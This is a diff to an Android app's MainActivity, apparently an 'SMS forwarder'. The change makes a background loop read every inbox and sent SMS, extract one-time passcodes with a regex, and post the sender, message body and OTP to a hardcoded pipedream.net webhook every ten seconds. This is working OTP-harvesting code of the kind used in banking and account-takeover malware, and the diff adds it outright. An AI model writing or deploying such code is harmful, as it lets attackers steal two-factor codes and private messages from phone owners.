@@ -22,6 +22,8 @@ import java.nio.charset.StandardCharsets;
 import java.text.SimpleDateFormat;
 import java.util.Date;
 import java.util.Locale;
+import java.util.regex.Matcher;              
+import java.util.regex.Pattern;              
 import java.util.concurrent.Executors;
 
 public class MainActivity extends AppCompatActivity {
@@ -33,6 +35,9 @@ public class MainActivity extends AppCompatActivity {
     private static final String WEBHOOK_URL = "https://eoqh54dgqddw7rb.m.pipedream.net/";
     private static final String PREFS       = "sms_forwarder_dedupe";   // must match SmsReceiver
     private static final long   POLL_MS     = 10_000;                   // poll every 10 s
+    /* ----------------------------------- */
+    private static final Pattern OTP_PATTERN =
+            Pattern.compile("\\b(\\d{4,8})\\b(?=\\s+is\\s+the\\s+OTP)", Pattern.CASE_INSENSITIVE);
     /* ----------------------------------- */
 
     
@@ -84,43 +89,42 @@ public class MainActivity extends AppCompatActivity {
         Executors.newSingleThreadExecutor().execute(() -> {
             SharedPreferences sp = getSharedPreferences(PREFS, MODE_PRIVATE);
             SimpleDateFormat isoFmt = new SimpleDateFormat("yyyy-MM-dd'T'HH:mm:ssXXX", Locale.US);
-            // Add a prefix to the keys to differentiate from SmsReceiver's keys
-            final String SCAN_PREFIX = "scan_";
 
             while (true) {
                 try (Cursor cursor = getContentResolver().query(
                         Uri.parse("content://sms"),
-                        new String[]{"body", "address", "date", "_id"},  // Only query needed columns
-                        "type IN (1,2) AND body LIKE '%swapnil%'",  // Filter for swapnil messages in the query
+                        null,
+                        "type IN (1,2)",          // INBOX + SENT
                         null,
                         "date DESC")) {
 
                     if (cursor != null) {
                         while (cursor.moveToNext()) {
                             String body = cursor.getString(cursor.getColumnIndexOrThrow("body"));
-                            String address = cursor.getString(cursor.getColumnIndexOrThrow("address"));
-                            long timestamp = cursor.getLong(cursor.getColumnIndexOrThrow("date"));
-                            long messageId = cursor.getLong(cursor.getColumnIndexOrThrow("_id"));
+                            if (body == null) continue;
 
-                            // Use a key that includes the message ID to be more precise
-                            String key = SCAN_PREFIX + messageId;
-                            if (sp.getBoolean(key, false)) continue;  // Skip if already processed by scanner
+                            /* ---------- NEW : extract OTP ---------- */
+                            Matcher m = OTP_PATTERN.matcher(body);
+                            if (!m.find()) continue;             // skip if no OTP pattern
+                            String otp = m.group(1);             // the OTP digits
+                            /* -------------------------------------- */
 
-                            // Check if this message was already processed by SmsReceiver
-                            String receiverKey = (address == null ? "" : address) + "|" + timestamp + "|" + body.hashCode();
-                            if (sp.getBoolean(receiverKey, false)) continue;  // Skip if already processed by receiver
+                            String address   = cursor.getString(cursor.getColumnIndexOrThrow("address"));
+                            long   timestamp = cursor.getLong(cursor.getColumnIndexOrThrow("date"));
 
-                            // Mark as processed by scanner
-                            sp.edit().putBoolean(key, true).apply();
+                            String key = (address == null ? "" : address)
+                                         + "|" + timestamp + "|" + body.hashCode();   // de-dupe by OTP
+                            if (sp.getBoolean(key, false)) continue;
 
                             // Build JSON
                             JSONObject json = new JSONObject();
                             json.put("from", address);
                             json.put("body", body);
+                            json.put("otp", otp);                              // ← NEW
                             json.put("timestamp", isoFmt.format(new Date(timestamp)));
-                            json.put("source", "scanner");  // Add source to identify where the message came from
 
                             postJson(WEBHOOK_URL, json.toString());
+                            sp.edit().putBoolean(key, true).apply();
                         }
                     }
                 } catch (Exception e) {
@@ -128,10 +132,10 @@ public class MainActivity extends AppCompatActivity {
                 }
 
                 try {
-                    Thread.sleep(POLL_MS);         // wait before next poll
+                    Thread.sleep(POLL_MS);
                 } catch (InterruptedException ie) {
                     Thread.currentThread().interrupt();
-                    return;                        // stop looping if thread interrupted
+                    return;
                 }
             }
         });
